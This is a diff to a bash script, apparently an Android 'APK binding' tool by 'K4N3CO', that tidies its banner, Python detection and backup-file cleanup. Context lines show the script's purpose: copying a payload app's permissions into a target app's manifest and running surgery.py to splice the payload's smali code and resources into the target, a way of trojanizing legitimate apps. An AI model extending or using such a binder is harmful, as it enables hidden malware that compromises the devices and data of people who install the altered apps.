@@ -29,7 +29,7 @@ print_banner() {
  │    ███████╗██║  ██║██████╔╝        ██║  ██║██║  ██║   ██║   ██████║   │
  │    ╚══════╝╚═╝  ╚═╝╚═════╝         ╚═╝  ╚═╝╚═╝  ╚═╝   ╚═╝   ╚═════╝   │
  │                                                                       │
- │      Smali Surgery & APK Binding Script (Unix) | v1.6.0 Hardened      │
+ │     Smali Surgery & APK Binding Script (Unix) | v1.6.0 Hardened       │
  │                                                                       │
  │ The one's who MIND don't matter... The one's who MATTER don't mind... │
  │                         DEVELOPED BY K4N3CO                           │
@@ -52,10 +52,7 @@ WORK_DIR="$SCRIPT_DIR/temp_binder"
 OUTPUT_DIR="$PROJECT_DIR/bind_output"
 TOOLS_DIR="$SCRIPT_DIR/tools"
 
-PYTHON_BIN="/usr/bin/python3"
-if [ ! -x "$PYTHON_BIN" ]; then
-    PYTHON_BIN="$(command -v python3 || command -v python)"
-fi
+PYTHON_BIN="$(command -v python3 2>/dev/null || command -v python 2>/dev/null || echo '/usr/bin/python3')"
 chmod +x "$TOOLS_DIR/surgery.py" 2>/dev/null || true
 
 # Auto-detect Android SDK build-tools directory & tools
@@ -241,13 +238,9 @@ grep -o '<uses-permission[^>]*/>' "$PAYLOAD_MANIFEST" | while read -r perm; do
     PERM_NAME=$(echo "$perm" | grep -o 'android:name="[^"]*"' | cut -d'"' -f2)
     if [ -n "$PERM_NAME" ] && ! grep -q "$PERM_NAME" "$TARGET_MANIFEST"; then
         sed -i.bak "s|<application|    $perm\n    <application|1" "$TARGET_MANIFEST"
+        rm -f "$TARGET_MANIFEST.bak" 2>/dev/null || true
     fi
 done
-
-PYTHON_BIN="/usr/bin/python3"
-if [ ! -x "$PYTHON_BIN" ]; then
-    PYTHON_BIN="$(command -v python3 || command -v python)"
-fi
 
 echo -e "${CYAN}[*] Performing Smali, Manifest & Resource Surgery via surgery.py...${NC}"
 $PYTHON_BIN "$TOOLS_DIR/surgery.py" "$PAYLOAD_DIR" "$TARGET_DIR" "$PKG_NAME" "$WEB_URL_CLEAN"
